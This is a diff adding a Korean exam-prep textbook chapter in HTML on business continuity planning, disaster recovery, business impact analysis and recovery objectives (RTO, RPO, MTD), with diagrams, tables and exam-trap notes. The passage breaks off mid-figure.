@@ -1,0 +1,1464 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>업무 연속성과 침해사고 대응 — 정보보안기사 2권 개념+문제집</title>
+<link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+
+<p class="book-head">2권 개념+문제집 · PART 07 정보보안 관리 · SECTION 28</p>
+<h1>업무 연속성과 침해사고 대응</h1>
+<p class="lead">앞의 장들은 사고가 일어나지 않게 막는 기술을 다뤘다. 이 장은 막지 못했을 때를 다룬다. 화재·정전·랜섬웨어(Ransomware)로 시스템이 멈췄을 때 업무를 얼마 안에 어디서 다시 돌릴지 정하는 업무 연속성 계획(BCP[Business Continuity Plan])과 재해 복구 계획(DRP[Disaster Recovery Plan]), 그 목표를 숫자로 적는 RTO(Recovery Time Objective)·RPO(Recovery Point Objective)·MTD(Maximum Tolerable Downtime), 목표를 맞추기 위한 복구 사이트와 백업·이중화를 먼저 본다. 이어서 해킹 같은 보안 사고가 났을 때 탐지 → 격리 → 근절 → 복구 → 교훈으로 이어지는 침해사고(Security Incident) 대응 절차, 그리고 그 과정에서 법정에서도 통하는 증거를 남기는 디지털 포렌식(Digital Forensics)을 다룬다. 시험에는 RTO와 RPO의 구분, 복구 사이트별 특징, 백업 방식별 복원 세트, BCP 수립 단계와 테스트 종류, 침해사고 대응 단계의 순서, 포렌식 5원칙과 휘발성 순서(Order of Volatility)가 되풀이해 나온다. 위험 분석(Risk Analysis) 자체는 SECTION 27, 로그 분석 도구는 SECTION 17에서 다뤘다.</p>
+
+<nav class="toc">
+<strong>이 장의 순서</strong>
+<ol>
+<li><a href="#s1">업무 연속성 관리의 큰 그림</a></li>
+<li><a href="#s2">BCP 수립 절차</a></li>
+<li><a href="#s3">사업 영향 분석(BIA)</a></li>
+<li><a href="#s4">복구 목표: RTO·RPO·MTD와 가용성</a></li>
+<li><a href="#s5">복구 사이트</a></li>
+<li><a href="#s6">백업과 이중화</a></li>
+<li><a href="#s7">계획의 테스트·훈련·유지보수</a></li>
+<li><a href="#s8">침해사고와 대응 조직</a></li>
+<li><a href="#s9">침해사고 대응 절차</a></li>
+<li><a href="#s10">격리·근절·복구의 실제</a></li>
+<li><a href="#s11">디지털 포렌식과 5원칙</a></li>
+<li><a href="#s12">포렌식 절차와 휘발성 순서</a></li>
+<li><a href="#s13">증거 획득과 무결성 입증</a></li>
+<li><a href="#s14">증거 분석 기법</a></li>
+<li><a href="#s15">한눈에 정리</a></li>
+</ol>
+</nav>
+
+<!-- ====================================================== 1 -->
+<h2 id="s1">1. 업무 연속성 관리의 큰 그림</h2>
+
+<div class="motive"><strong>왜 등장했나</strong>
+예전의 복구 대책은 "전산실이 불타면 테이프로 서버를 되살린다"는 IT 부서의 일이었다. 그런데 서버를 되살려도 그 서버를 쓸 직원이 출근할 사무실이 없거나, 거래처에 연락할 전화번호부가 불탔다면 회사는 여전히 멈춰 있다. 또 모든 시스템을 똑같이 빨리 살릴 돈은 어느 회사에도 없다. 그래서 질문이 바뀌었다. "어떤 <em>업무</em>를, 얼마 안에, 어느 수준까지 다시 돌려야 회사가 버티는가?" 이 질문에 답하는 경영 활동이 업무 연속성 관리이고, IT 복구는 그 안의 한 부분이 되었다.
+</div>
+
+<p><strong>업무 연속성 관리</strong>(BCM, Business Continuity Management)는 조직의 핵심 업무를 중단시킬 수 있는 위협(Threat)을 식별하고, 중단이 일어나도 미리 정한 수준과 시간 안에 업무를 이어 가거나 재개할 수 있도록 계획·자원·훈련을 갖추고 계속 개선하는 경영 활동이다. 그 결과물로 나오는 문서가 <strong>업무 연속성 계획</strong>(BCP, Business Continuity Plan)이고, 그 가운데 정보시스템과 데이터를 대체 설비에서 복구하는 부분만 떼어 낸 것이 <strong>재해 복구 계획</strong>(DRP, Disaster Recovery Plan)이다. BCP는 교재에 따라 "사업 연속성 계획"이라고도 한다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="f1t" xmlns="http://www.w3.org/2000/svg"><title id="f1t">BCM, BCP, DRP의 포함 관계</title><defs></defs>
+<rect x="10" y="10" width="700" height="280" rx="10" class="bx-note"/>
+<text x="30" y="36" class="t-b">업무 연속성 관리(BCM) — 정책·조직·위험 평가·교육·검토의 경영 순환</text>
+<rect x="30" y="52" width="660" height="196" rx="8" class="bx-key"/>
+<text x="50" y="76" class="t-b">업무 연속성 계획(BCP) — 핵심 업무를 정한 시간 안에 이어 가기 위한 계획 전체</text>
+<rect x="50" y="92" width="145" height="140" rx="6" class="bx-plain"/>
+<text x="122" y="116" class="t-c t-b">비상 대응</text><text x="122" y="140" class="t-c t-s">대피·인명 보호</text><text x="122" y="160" class="t-c t-s">초기 피해 통제</text><text x="122" y="180" class="t-c t-s">비상 연락망</text>
+<rect x="205" y="92" width="150" height="140" rx="6" class="bx-proc"/>
+<text x="280" y="116" class="t-c t-b">재해 복구(DRP)</text><text x="280" y="140" class="t-c t-s">IT 시스템·데이터</text><text x="280" y="160" class="t-c t-s">대체 사이트 가동</text><text x="280" y="180" class="t-c t-s">백업에서 복원</text><text x="280" y="200" class="t-c t-s">IT 부서 주관</text>
+<rect x="365" y="92" width="150" height="140" rx="6" class="bx-plain"/>
+<text x="440" y="116" class="t-c t-b">업무 재개</text><text x="440" y="140" class="t-c t-s">대체 사무 공간</text><text x="440" y="160" class="t-c t-s">수작업 대체 절차</text><text x="440" y="180" class="t-c t-s">인력·공급망</text>
+<rect x="525" y="92" width="150" height="140" rx="6" class="bx-plain"/>
+<text x="600" y="116" class="t-c t-b">위기 소통</text><text x="600" y="140" class="t-c t-s">고객·언론 공지</text><text x="600" y="160" class="t-c t-s">감독기관 보고</text><text x="600" y="180" class="t-c t-s">임직원 안내</text>
+<text x="360" y="274" class="t-c t-s">보안 사고에 특화된 침해사고 대응 계획은 BCP와 별도로 두되, 사고가 업무 중단으로 커지면 BCP를 발동한다</text>
+</svg>
+<figcaption><b>그림 28-1</b> BCM ⊃ BCP ⊃ DRP. DRP는 BCP의 IT 복구 부분이다. 범위가 넓은 쪽이 업무 중심, 좁은 쪽이 기술 중심이다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>구분</th><th>업무 연속성 계획(BCP)</th><th>재해 복구 계획(DRP)</th></tr></thead>
+<tbody>
+<tr><th>질문</th><td>어떤 업무를 얼마 안에 이어 갈 것인가</td><td>어떤 시스템을 어디서 얼마 안에 되살릴 것인가</td></tr>
+<tr><th>범위</th><td>업무 프로세스 전체: 사람, 장소, 공급망, 소통, IT</td><td>정보시스템, 네트워크, 데이터</td></tr>
+<tr><th>주관</th><td>경영진, 업무 부서</td><td>IT 부서</td></tr>
+<tr><th>시점</th><td>중단 전 예방부터 정상 복귀까지 전 기간</td><td>재해 선언 뒤 대체 설비 가동과 원상 복귀</td></tr>
+<tr><th>핵심 산출물</th><td>BIA(Business Impact Analysis) 결과, 업무별 복구 우선순위, 연속성 전략</td><td>복구 사이트, 백업 체계, 시스템별 복구 절차서</td></tr>
+</tbody>
+</table>
+</div>
+
+<p>업무를 멈추게 하는 원인은 자연재해(지진, 홍수, 태풍), 인적 재해(화재, 테러, 파업, 운영자 실수, 내부자 범행), 기술적 재해(정전, 장비 고장, 통신 두절, 소프트웨어 오류), 그리고 보안 사고(랜섬웨어, DDoS[Distributed Denial of Service], 데이터 파괴)로 나눌 수 있다. BCP는 원인이 무엇이든 "건물을 못 쓴다", "시스템을 못 쓴다", "사람이 없다", "데이터가 없다"처럼 <strong>결과로 나타나는 중단 시나리오</strong>를 기준으로 세우는 것이 효율적이다. 원인마다 계획을 따로 세우면 끝이 없기 때문이다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 230" role="img" aria-labelledby="f2t" xmlns="http://www.w3.org/2000/svg"><title id="f2t">재해 이후 단계와 담당 계획</title><defs><marker id="a28-2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="60" width="110" height="50" rx="6" class="bx-cipher"/><text x="65" y="82" class="t-c t-b">재해 발생</text><text x="65" y="100" class="t-c t-s">중단 시작</text>
+<rect x="150" y="60" width="120" height="50" rx="6" class="bx-plain"/><text x="210" y="82" class="t-c t-b">비상 대응</text><text x="210" y="100" class="t-c t-s">인명·피해 통제</text>
+<rect x="300" y="60" width="120" height="50" rx="6" class="bx-proc"/><text x="360" y="82" class="t-c t-b">재해 선언</text><text x="360" y="100" class="t-c t-s">복구 계획 발동</text>
+<rect x="450" y="60" width="120" height="50" rx="6" class="bx-proc"/><text x="510" y="82" class="t-c t-b">대체 운영</text><text x="510" y="100" class="t-c t-s">복구 사이트 가동</text>
+<rect x="600" y="60" width="110" height="50" rx="6" class="bx-plain"/><text x="655" y="82" class="t-c t-b">원상 복귀</text><text x="655" y="100" class="t-c t-s">주 사이트 재가동</text>
+<path d="M120 85 H148" class="ln" marker-end="url(#a28-2)"/><path d="M270 85 H298" class="ln" marker-end="url(#a28-2)"/><path d="M420 85 H448" class="ln" marker-end="url(#a28-2)"/><path d="M570 85 H598" class="ln" marker-end="url(#a28-2)"/>
+<path d="M150 135 H710" class="ln-thin"/><path d="M150 130 V140 M710 130 V140" class="ln-thin"/>
+<text x="430" y="155" class="t-c t-s">BCP가 다루는 범위(사전 준비 포함)</text>
+<path d="M300 180 H710" class="ln-thin"/><path d="M300 175 V185 M710 175 V185" class="ln-thin"/>
+<text x="505" y="200" class="t-c t-s">DRP가 다루는 범위(IT 복구)</text>
+<text x="360" y="30" class="t-c t-s">재해 선언(Declaration) 기준을 미리 정해 두어야 망설이다 MTD를 넘기지 않는다</text>
+</svg>
+<figcaption><b>그림 28-2</b> 재해 뒤 시간 흐름. 재해를 "선언"(Declaration)하는 순간부터 대체 운영 비용이 들기 때문에 선언 기준(예: 예상 중단 4시간 초과)을 계획에 적어 둔다.</figcaption>
+</figure>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>"DRP가 BCP를 포함한다"는 틀리다. <strong>BCP가 더 넓고</strong> DRP는 그 안의 IT 복구 부분이다.</li>
+<li>BCP의 목적은 <strong>모든 업무의 무중단</strong>이 아니다. 핵심 업무를 정한 수준과 시간 안에 이어 가는 것이며, 무엇이 핵심인지는 BIA로 정한다.</li>
+<li>BCP의 최우선 고려 대상은 데이터나 시스템이 아니라 <strong>사람의 안전</strong>이다. 인명 보호가 언제나 1순위다.</li>
+</ul>
+</div>
+
+<div class="tip"><strong>표준과 인증</strong>
+업무 연속성 관리를 경영시스템으로 운영하기 위한 국제 표준이 ISO 22301(업무 연속성 경영시스템, BCMS)이다. 정보보호 및 개인정보보호 관리체계 인증(ISMS-P)에도 재해 복구 관련 통제 항목이 들어 있으므로 BCP는 SECTION 26·29와 이어진다.
+</div>
+
+<!-- ====================================================== 2 -->
+<h2 id="s2">2. BCP 수립 절차</h2>
+
+<div class="motive"><strong>왜 절차가 정해져 있나</strong>
+BCP를 "복구 사이트를 하나 계약하자"에서 시작하면 거꾸로 된다. 어떤 업무가 몇 시간 멈추면 회사가 무너지는지 모르는 상태에서 사이트를 고르면, 필요 없는 업무에 큰돈을 쓰거나 정작 핵심 업무는 하루 넘게 멈추게 된다. 그래서 "범위 → 영향 분석 → 전략 → 계획 → 시험·유지"라는 순서가 굳어졌다. 앞 단계의 숫자가 뒤 단계의 근거가 된다.
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 290" role="img" aria-labelledby="f3t" xmlns="http://www.w3.org/2000/svg"><title id="f3t">BCP 수립 5단계와 산출물</title><defs><marker id="a28-3" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="20" width="128" height="64" rx="6" class="bx-key"/><text x="74" y="46" class="t-c t-b">① 범위 설정</text><text x="74" y="66" class="t-c t-s">및 기획</text>
+<rect x="152" y="20" width="128" height="64" rx="6" class="bx-key"/><text x="216" y="46" class="t-c t-b">② 사업 영향</text><text x="216" y="66" class="t-c t-s">분석(BIA)</text>
+<rect x="294" y="20" width="128" height="64" rx="6" class="bx-proc"/><text x="358" y="46" class="t-c t-b">③ 복구 전략</text><text x="358" y="66" class="t-c t-s">개발</text>
+<rect x="436" y="20" width="128" height="64" rx="6" class="bx-proc"/><text x="500" y="46" class="t-c t-b">④ 복구 계획</text><text x="500" y="66" class="t-c t-s">수립(문서화)</text>
+<rect x="578" y="20" width="132" height="64" rx="6" class="bx-plain"/><text x="644" y="46" class="t-c t-b">⑤ 테스트</text><text x="644" y="66" class="t-c t-s">및 유지보수</text>
+<path d="M138 52 H150" class="ln" marker-end="url(#a28-3)"/><path d="M280 52 H292" class="ln" marker-end="url(#a28-3)"/><path d="M422 52 H434" class="ln" marker-end="url(#a28-3)"/><path d="M564 52 H576" class="ln" marker-end="url(#a28-3)"/>
+<rect x="10" y="110" width="128" height="120" rx="6" class="bx"/><text x="74" y="132" class="t-c t-s">경영진 승인·지원</text><text x="74" y="154" class="t-c t-s">BCP 조직 구성</text><text x="74" y="176" class="t-c t-s">대상 업무·지역</text><text x="74" y="198" class="t-c t-s">예산·일정</text>
+<rect x="152" y="110" width="128" height="120" rx="6" class="bx"/><text x="216" y="132" class="t-c t-s">핵심 업무 식별</text><text x="216" y="154" class="t-c t-s">중단 영향 평가</text><text x="216" y="176" class="t-c t-s">MTD·RTO·RPO</text><text x="216" y="198" class="t-c t-s">복구 우선순위</text>
+<rect x="294" y="110" width="128" height="120" rx="6" class="bx"/><text x="358" y="132" class="t-c t-s">복구 사이트 선택</text><text x="358" y="154" class="t-c t-s">백업·이중화 방식</text><text x="358" y="176" class="t-c t-s">비용 대비 효과</text><text x="358" y="198" class="t-c t-s">경영진 승인</text>
+<rect x="436" y="110" width="128" height="120" rx="6" class="bx"/><text x="500" y="132" class="t-c t-s">역할·연락망</text><text x="500" y="154" class="t-c t-s">발동(선언) 기준</text><text x="500" y="176" class="t-c t-s">단계별 절차서</text><text x="500" y="198" class="t-c t-s">복귀 절차</text>
+<rect x="578" y="110" width="132" height="120" rx="6" class="bx"/><text x="644" y="132" class="t-c t-s">테스트·훈련</text><text x="644" y="154" class="t-c t-s">교육·인식 제고</text><text x="644" y="176" class="t-c t-s">변경 시 갱신</text><text x="644" y="198" class="t-c t-s">정기 검토</text>
+<path d="M644 230 V262 H74 V232" class="ln-dash" marker-end="url(#a28-3)"/>
+<text x="360" y="280" class="t-c t-s">테스트 결과와 조직·시스템 변경이 다시 범위와 BIA로 돌아간다(지속적 개선)</text>
+</svg>
+<figcaption><b>그림 28-3</b> BCP 수립 5단계. 위 칸이 단계, 아래 칸이 그 단계의 주요 활동과 산출물이다. 단계 이름은 교재마다 조금씩 다르지만 순서는 같다.</figcaption>
+</figure>
+
+<ol class="steps">
+<li><strong>프로젝트 범위 설정 및 기획</strong>: 경영진의 승인과 예산을 받고, BCP 위원회(또는 추진 조직)를 만들고, 어떤 사업장·업무를 대상으로 할지 정한다. 경영진 지원이 없는 BCP는 예산이 드는 단계에서 멈추므로 가장 먼저 확보한다.</li>
+<li><strong>사업 영향 분석</strong>: 업무가 중단됐을 때 시간에 따라 얼마나 손실이 커지는지 평가해 핵심 업무와 복구 우선순위, 복구 목표 시간을 정한다(3절).</li>
+<li><strong>복구 전략 개발</strong>: BIA가 정한 목표를 만족시키는 방법 중 비용이 가장 합리적인 것을 고른다. 복구 사이트 종류, 백업 주기, 이중화 수준, 대체 인력·수작업 절차가 여기서 정해진다(5·6절).</li>
+<li><strong>복구 계획 수립</strong>: 실제 상황에서 따라 할 수 있는 문서로 만든다. 누가 재해를 선언하는가, 누구에게 어떤 순서로 연락하는가, 시스템별로 어떤 순서로 복구하는가, 언제 어떻게 원래 장소로 돌아오는가를 적는다.</li>
+<li><strong>테스트 및 유지보수</strong>: 계획이 실제로 작동하는지 시험하고, 담당자를 훈련하고, 조직·시스템이 바뀔 때마다 계획을 고친다(7절).</li>
+</ol>
+
+<div class="deep"><strong>심화 — 다른 단계 구분</strong>
+<p>미국 연방 기관용 비상 계획 지침은 같은 내용을 7단계로 나눈다. 비상 계획 정책 수립 → BIA → 예방 통제(Preventive Control) 식별 → 복구 전략 수립 → 비상 계획 작성 → 테스트·훈련·연습 → 계획 유지보수. 5단계 구분과 비교하면 "정책 수립"이 범위 설정에, "예방 통제 식별"이 전략 개발 앞부분에 해당한다. 예방 통제(무정전 전원장치, 소화 설비, 이중화)를 따로 세운 것은, 중단을 아예 줄이는 투자가 복구 투자보다 싼 경우가 많기 때문이다. 시험에서 단계 이름이 낯설어도 "BIA가 전략보다 앞, 테스트·유지보수가 마지막"이라는 뼈대는 같다.</p>
+</div>
+
+<h3>복구 계획 문서에 들어가는 것</h3>
+
+<table>
+<thead><tr><th>항목</th><th>내용</th><th>빠지면 생기는 일</th></tr></thead>
+<tbody>
+<tr><th>발동 기준과 권한</th><td>누가, 어떤 조건에서 재해를 선언하는가</td><td>책임자가 망설이는 동안 MTD를 넘긴다</td></tr>
+<tr><th>조직과 역할</th><td>복구 총괄, 구조팀(Rescue Team, 재해 직후 인명·초기 비상 대응), 복구팀(Recovery Team, 대체 사이트 가동), 복원팀(Salvage Team, 원 사이트 복구), 대외 소통 담당</td><td>같은 일을 두 팀이 하거나 아무도 안 한다</td></tr>
+<tr><th>비상 연락망</th><td>담당자와 대리인, 공급업체, 기관 연락처(종이 사본 포함)</td><td>연락처가 다운된 서버 안에만 있다</td></tr>
+<tr><th>복구 절차</th><td>업무·시스템별 복구 순서, 필요한 백업 매체, 설정 정보</td><td>복구 순서가 꼬여 의존 시스템이 안 뜬다</td></tr>
+<tr><th>복귀 절차</th><td>원 사이트 점검, 데이터 동기화, 업무 이전 순서</td><td>복귀 과정에서 두 번째 중단이 난다</td></tr>
+</tbody>
+</table>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li>BCP 수립에서 <strong>가장 먼저</strong> 할 일은 경영진의 지원 확보와 범위 설정이다. "BIA부터"라고 답하면 틀린다. 전략 개발이 BIA보다 앞설 수도 없다.</li>
+<li>BCP 문서는 한 번 만들고 끝나는 것이 아니다. 조직 개편, 시스템 교체, 담당자 변경 때마다 갱신하지 않으면 곧 쓸모없는 문서가 된다.</li>
+<li>계획서와 연락망은 <strong>재해로 못 쓰게 될 장소 밖</strong>(원격지, 종이 사본, 클라우드)에도 둔다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 3 -->
+<h2 id="s3">3. 사업 영향 분석(BIA)</h2>
+
+<div class="motive"><strong>왜 필요한가</strong>
+"우리 회사는 모든 시스템이 중요하다"는 말은 아무것도 정하지 못한다. 복구 자원은 한정돼 있으므로 어떤 업무를 먼저, 얼마나 빨리 살릴지 근거가 필요하다. 사업 영향 분석은 "이 업무가 1시간, 하루, 일주일 멈추면 무엇을 잃는가"를 업무마다 따져서 그 근거를 숫자로 만든다.
+</div>
+
+<p><strong>사업 영향 분석</strong>(BIA, Business Impact Analysis)은 업무가 중단됐을 때 시간 경과에 따라 조직이 입는 재무적·비재무적 영향을 업무별로 평가해, 핵심 업무와 그 업무의 최대 허용 중단 시간, 복구 우선순위, 복구에 필요한 자원을 정하는 분석이다. 교재에 따라 "업무 영향 분석", "사업영향평가"라고도 부른다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 200" role="img" aria-labelledby="f4t" xmlns="http://www.w3.org/2000/svg"><title id="f4t">BIA 수행 절차</title><defs><marker id="a28-4" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="30" width="130" height="60" rx="6" class="bx-plain"/><text x="75" y="55" class="t-c t-b">업무 식별</text><text x="75" y="75" class="t-c t-s">프로세스 목록</text>
+<rect x="155" y="30" width="130" height="60" rx="6" class="bx-plain"/><text x="220" y="55" class="t-c t-b">영향 평가</text><text x="220" y="75" class="t-c t-s">시간대별 손실</text>
+<rect x="300" y="30" width="130" height="60" rx="6" class="bx-key"/><text x="365" y="55" class="t-c t-b">MTD 산정</text><text x="365" y="75" class="t-c t-s">견딜 수 있는 한계</text>
+<rect x="445" y="30" width="130" height="60" rx="6" class="bx-key"/><text x="510" y="55" class="t-c t-b">RTO·RPO 설정</text><text x="510" y="75" class="t-c t-s">복구 목표</text>
+<rect x="590" y="30" width="120" height="60" rx="6" class="bx-proc"/><text x="650" y="55" class="t-c t-b">자원·의존성</text><text x="650" y="75" class="t-c t-s">우선순위 확정</text>
+<path d="M140 60 H153" class="ln" marker-end="url(#a28-4)"/><path d="M285 60 H298" class="ln" marker-end="url(#a28-4)"/><path d="M430 60 H443" class="ln" marker-end="url(#a28-4)"/><path d="M575 60 H588" class="ln" marker-end="url(#a28-4)"/>
+<rect x="10" y="120" width="700" height="60" rx="6" class="bx-note"/>
+<text x="360" y="144" class="t-c t-s">자료 수집: 업무 담당자 인터뷰, 설문, 워크숍, 재무 자료 / 정량 영향(매출·벌금·위약금)과 정성 영향(평판·고객 신뢰·법규 위반)을 함께 본다</text>
+<text x="360" y="166" class="t-c t-s">의존성: 결제 업무가 인증 서버·DB·외부 VAN에 기대면 그 셋의 RTO는 결제 업무의 RTO보다 짧거나 같아야 한다</text>
+</svg>
+<figcaption><b>그림 28-4</b> BIA 절차. 결과물은 "업무별 MTD·RTO·RPO 표"와 "복구 우선순위"다.</figcaption>
+</figure>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="f5t" xmlns="http://www.w3.org/2000/svg"><title id="f5t">중단 시간에 따른 손실 증가와 MTD</title><defs><marker id="a28-5" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<path d="M70 250 H690" class="ln" marker-end="url(#a28-5)"/><path d="M70 250 V30" class="ln" marker-end="url(#a28-5)"/>
+<text x="690" y="272" class="t-e t-s">중단 시간</text><text x="80" y="34" class="t-s">누적 손실</text>
+<path d="M70 248 C 200 244, 300 230, 380 190 S 520 70, 600 46" class="ln-bad"/>
+<path d="M70 120 H690" class="ln-dash"/><text x="686" y="112" class="t-e t-s">조직이 감당할 수 있는 손실 한계</text>
+<path d="M455 250 V120" class="ln-dash"/><text x="455" y="270" class="t-c t-b">MTD</text>
+<path d="M330 250 V205" class="ln-thin"/><text x="330" y="270" class="t-c">RTO</text>
+<rect x="90" y="150" width="190" height="56" rx="6" class="bx-note"/>
+<text x="185" y="172" class="t-c t-s">초기: 대기 주문·지연 처리로</text><text x="185" y="192" class="t-c t-s">손실이 완만하게 늘어난다</text>
+<rect x="480" y="160" width="200" height="56" rx="6" class="bx-cipher"/>
+<text x="580" y="182" class="t-c t-s">한계 이후: 고객 이탈·계약 위반</text><text x="580" y="202" class="t-c t-s">법규 위반으로 급증</text>
+</svg>
+<figcaption><b>그림 28-5</b> 중단 시간과 누적 손실(개념도). 손실 곡선이 한계선을 넘는 지점이 최대 허용 중단 시간(MTD)이고, 복구 목표 시간(RTO)은 그보다 앞에 둔다.</figcaption>
+</figure>
+
+<h3>계산 예: 업무 네 개의 우선순위</h3>
+
+<p>온라인 쇼핑몰이 BIA를 한 결과가 아래와 같다고 하자. 손실은 중단 1시간당 직접 손실이고, MTD는 업무 담당자 인터뷰와 계약·법규 조건으로 정했다.</p>
+
+<table>
+<thead><tr><th>업무</th><th>시간당 손실</th><th>비재무 영향</th><th>MTD</th><th class="c">우선순위</th></tr></thead>
+<tbody>
+<tr><td>온라인 결제</td><td>5,000만 원</td><td>고객 이탈, 카드사 계약 위반</td><td>4시간</td><td class="c">1</td></tr>
+<tr><td>주문·배송 조회</td><td>500만 원</td><td>고객 문의 폭주</td><td>24시간</td><td class="c">2</td></tr>
+<tr><td>급여 처리</td><td>거의 없음(지급일 전)</td><td>지급일 넘기면 법규 위반</td><td>5일(지급일 기준)</td><td class="c">3</td></tr>
+<tr><td>사내 게시판</td><td>거의 없음</td><td>불편</td><td>2주</td><td class="c">4</td></tr>
+</tbody>
+</table>
+
+<figure class="fig">
+<svg viewBox="0 0 720 230" role="img" aria-labelledby="f6t" xmlns="http://www.w3.org/2000/svg"><title id="f6t">업무별 MTD 막대와 복구 순서</title><defs></defs>
+<text x="20" y="40" class="t-b">온라인 결제</text><rect x="170" y="24" width="30" height="24" rx="3" class="bx-cipher"/><text x="210" y="41" class="t-s">4시간 → 핫·미러 사이트, 실시간 복제</text>
+<text x="20" y="90" class="t-b">주문·배송 조회</text><rect x="170" y="74" width="110" height="24" rx="3" class="bx-key"/><text x="290" y="91" class="t-s">24시간 → 핫·웜 사이트, 수시간 단위 백업</text>
+<text x="20" y="140" class="t-b">급여 처리</text><rect x="170" y="124" width="260" height="24" rx="3" class="bx-plain"/><text x="440" y="141" class="t-s">5일 → 웜 사이트, 일 단위 백업</text>
+<text x="20" y="190" class="t-b">사내 게시판</text><rect x="170" y="174" width="460" height="24" rx="3" class="bx-proc"/><text x="640" y="191" class="t-s">2주 → 콜드</text>
+<text x="360" y="222" class="t-c t-s">막대 길이는 MTD의 대략적 크기(로그 눈금 느낌으로 단순화). 짧을수록 먼저, 비싸게 복구한다.</text>
+</svg>
+<figcaption><b>그림 28-6</b> BIA 결과를 복구 전략으로 옮긴 예. MTD가 짧은 업무일수록 비싼 복구 수단이 정당화된다(막대 길이 단순화).</figcaption>
+</figure>
+
+<p>급여 처리처럼 평소에는 손실이 거의 없다가 특정 날짜에 갑자기 치명적이 되는 업무가 있다. BIA는 이런 <strong>시기 의존성</strong>(월말 결산, 연말정산, 수강 신청 기간)을 놓치지 않아야 한다. 또 결제 업무가 인증 서버와 DB에 의존한다면 그 둘의 복구 순서는 결제보다 앞이어야 한다. 업무의 우선순위를 그대로 시스템 복구 순서로 옮기면 의존 관계 때문에 실패할 수 있다.</p>
+
+<div class="trap"><strong>시험 함정</strong>
+<ul>
+<li><strong>BIA와 위험 평가는 다르다.</strong> 위험 평가(Risk Assessment, SECTION 27)는 "어떤 위협이 얼마나 자주 일어나는가(가능성)"를 따지고, BIA는 원인과 관계없이 "중단되면 얼마나 아픈가(영향)"를 따진다. BIA는 발생 확률을 묻지 않는다.</li>
+<li>BIA의 영향에는 재무적 손실만 들어가지 않는다. 평판, 고객 신뢰, 법규 위반, 인명 같은 <strong>비재무적(정성적) 영향</strong>도 평가한다.</li>
+<li>BIA의 정보는 IT 부서보다 <strong>업무 담당자</strong>에게서 나온다. 시스템이 아니라 업무의 중단 영향을 묻기 때문이다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 4 -->
+<h2 id="s4">4. 복구 목표: RTO·RPO·MTD와 가용성</h2>
+
+<div class="motive"><strong>왜 숫자로 정하나</strong>
+"최대한 빨리 복구한다"는 목표는 검증할 수 없고, 예산을 정할 수도 없다. 복구 사이트를 고를 때 필요한 질문은 둘뿐이다. "멈춘 뒤 얼마 안에 다시 돌아야 하는가?" 그리고 "다시 돌았을 때 몇 분, 몇 시간 치 데이터를 잃어도 되는가?" 앞의 질문이 RTO, 뒤의 질문이 RPO다. 둘은 서로 다른 투자로 맞춘다. RTO는 대기 설비로, RPO는 백업 주기와 복제 방식으로.
+</div>
+
+<ul>
+<li><strong>목표 복구 시간</strong>(RTO, Recovery Time Objective): 중단이 일어난 시점부터 업무(또는 시스템)를 다시 가동할 때까지 허용되는 최대 시간이다. "얼마나 오래 멈춰도 되는가"를 정한다.</li>
+<li><strong>목표 복구 시점</strong>(RPO, Recovery Point Objective): 중단이 일어났을 때 데이터를 되돌릴 수 있어야 하는 과거 시점, 즉 잃어도 되는 데이터의 최대 시간 폭이다. "얼마만큼의 데이터를 잃어도 되는가"를 정한다.</li>
+<li><strong>최대 허용 중단 시간</strong>(MTD, Maximum Tolerable Downtime): 업무가 중단돼도 조직이 회복 불가능한 피해 없이 견딜 수 있는 최대 시간이다. 표준에 따라 MTPD(Maximum Tolerable Period of Disruption)라고 쓰고, MAO(Maximum Acceptable Outage)도 같은 뜻으로 쓰인다.</li>
+<li><strong>업무 복구 시간</strong>(WRT, Work Recovery Time): 시스템이 다시 뜬 뒤 데이터 검증, 누락 거래 재입력, 정합성 확인을 거쳐 업무를 정상으로 돌리는 데 드는 시간이다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 270" role="img" aria-labelledby="f7t" xmlns="http://www.w3.org/2000/svg"><title id="f7t">RPO와 RTO의 시간축</title><defs><marker id="a28-7" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="b28-7" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<path d="M30 130 H700" class="ln" marker-end="url(#a28-7)"/><text x="700" y="152" class="t-e t-s">시간</text>
+<rect x="150" y="112" width="16" height="36" rx="3" class="bx-key"/><text x="158" y="104" class="t-c t-s">마지막 백업</text>
+<rect x="352" y="100" width="16" height="60" rx="3" class="bx-cipher"/><text x="360" y="92" class="t-c t-bad">재해 발생</text>
+<rect x="560" y="112" width="16" height="36" rx="3" class="bx-proc"/><text x="568" y="104" class="t-c t-s">시스템 재가동</text>
+<path d="M166 190 H350" class="ln" marker-start="url(#b28-7)" marker-end="url(#a28-7)"/>
+<text x="258" y="182" class="t-c t-b">RPO</text><text x="258" y="212" class="t-c t-s">이 사이의 데이터는 잃는다</text>
+<path d="M370 190 H558" class="ln" marker-start="url(#b28-7)" marker-end="url(#a28-7)"/>
